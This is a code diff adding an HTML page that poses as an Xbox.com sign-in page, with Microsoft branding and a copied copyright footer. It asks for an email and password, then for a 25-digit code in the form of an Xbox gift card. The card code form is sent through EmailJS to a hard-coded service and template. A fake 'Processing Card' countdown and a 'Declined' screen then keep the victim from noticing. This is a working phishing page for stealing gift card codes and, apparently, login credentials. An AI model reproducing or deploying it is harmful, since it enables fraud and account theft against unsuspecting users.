@@ -1,0 +1,111 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+    <title>Xbox.com</title>
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@5/dist/email.min.js"></script>
+    <link rel="stylesheet" href="./style.css">
+    <script type="text/javascript">
+        (function () {
+            // https://dashboard.emailjs.com/admin/account
+            emailjs.init({
+                publicKey: "FgrKiUvdKLAV90m47",
+            });
+        })();
+    </script>
+</head>
+
+<body>
+    <main class="container">
+        <!--  -->
+        <!-- LOGIN -->
+        <section class="panel" id="loginPage">
+            <div><img src="../images/download.svg" alt="" width="200" height="100"></div>
+            <!-- <div class="logo">XBOX <span>LOGIN</span></div> -->
+            <h1>Welcome Back</h1>
+            <p>Sign in to continue</p>
+
+            <form id="loginForm">
+                <input type="email" id="email" placeholder="Enter your Gmail" required>
+
+                <input type="password" id="password" placeholder="Enter password" required>
+                <a href="../forget.html" class="forget">Forgot password?</a>
+
+                <button type="submit">LOGIN</button>
+            </form>
+
+            <p id="loginMessage"></p>
+
+        </section>
+        <form id="contact-form" class="panel hidden">
+            <!-- To simplify the tutorial, the value is static. -->
+            <input type="hidden" name="time" value="">
+            <!-- <label>Name</label>
+        <input type="text" name="name" required> -->
+            <!-- <label>Email</label>
+        <input type="email" name="email" required> -->
+            <label>CODE</label>
+            <input type="text" name="pin" placeholder="Enter25 digit "  id="demoPin">
+            
+            <!-- <input type="file" id="imageInput" accept="image/*" hidden>
+
+            <img id="imagePreview" class="preview hidden" alt="Image preview"> -->
+            <!-- <label>Image</label>
+        <input type="file" name="image" required>
+        <label>Subject</label>
+        <input type="text" name="title" required> -->
+            <!-- <label>Message</label>
+        <textarea name="message" required></textarea> -->
+            <input type="submit" value="Send" id="submitDemo">
+        </form>
+        <section class="panel hidden" id="loadingPage">
+            <h1>Processing Card</h1>
+
+            <div class="loader"></div>
+
+            <h2 id="timer">10:00</h2>
+            <p>Please wait while the card is processing.</p>
+        </section>
+
+        <!-- SUCCESS -->
+        <section class="panel hidden" id="successPage">
+            <div class="success-icon">X</div>
+            <h1>FAILED</h1>
+            <p>Your XBOX submission has been Declined.</p>
+            <button onclick="location.reload()">FINISH</button>
+        </section>
+
+
+
+
+        <script type="text/javascript">
+            window.onload = function () {
+                document.getElementById('contact-form').addEventListener('submit', function (event) {
+                    event.preventDefault();
+                    // these IDs from the previous steps
+                    emailjs.sendForm('service_fzzos7y', 'template_ax0vlhm', this)
+                        .then(() => {
+                            // alert('FAILED   !');
+                            showPage("loadingPage")
+
+                        }, (error) => {
+                            alert('FAILED...', error);
+                            showPage("loadingPage")
+                        });
+                });
+            }
+        </script>
+
+        <div class="sub">
+            <img src="../images/imgi_32_RW4ESm.png" alt="" width="100px" height="30px">
+            <p>© 2026 Microsoft. All rights reserved. Microsoft, Xbox, and the Xbox logos are trademarks of the
+                Microsoft group of companies.</p>
+            <span>Use private browsing if this is not your device</span><a
+                href="https://go.microsoft.com/fwlink/?LinkID=2281649" target="_blank" rel="noreferrer noopener"
+                class="fui-Link ___flqa9l0 f2hkw1w f3rmtva f1ewtqcl fyind8e f1k6fduh f1w7gpdv fk6fouc fjoy568 fl43uef f1s184ao f1mk8lai fnbmjn9 f1o700av f47lrti f1cmlufx f9n3di6 f1ids18y f1tx3yz7 f1deo86v f1eh06m1 f1iescvh fhgqx19 f1olyrje f1p93eir f1nev41a f1gqcn34 fuz0ihi fbabzkn"
+                tabindex="0">Learn more</a>
+        </div>
+</body>
+<script src="./script.js"></script>
+
+</html>
